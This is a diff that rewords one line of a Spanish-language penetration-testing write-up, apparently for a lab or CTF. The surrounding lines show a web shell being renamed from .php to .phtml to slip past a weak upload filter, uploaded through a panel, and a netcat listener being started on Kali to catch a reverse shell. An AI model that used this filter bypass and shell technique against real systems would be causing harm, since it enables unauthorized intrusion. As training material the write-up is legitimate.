@@ -76,7 +76,7 @@ El problema: el panel **bloquea los archivos `.php`**. Pero el filtro es flojo y
 mv shell.php shell.phtml
 ```
 
-Subí `shell.phtml` por el panel y la web respondió con un *"O arquivo foi upado com sucesso!"*. Antes de abrirla, dejé el listener a la escucha en Kali:
+Subí `shell.phtml` por el panel y la web confirmó que el archivo se había subido correctamente. Antes de abrirla, dejé el listener a la escucha en Kali:
 
 ```bash
 nc -lvnp 4444
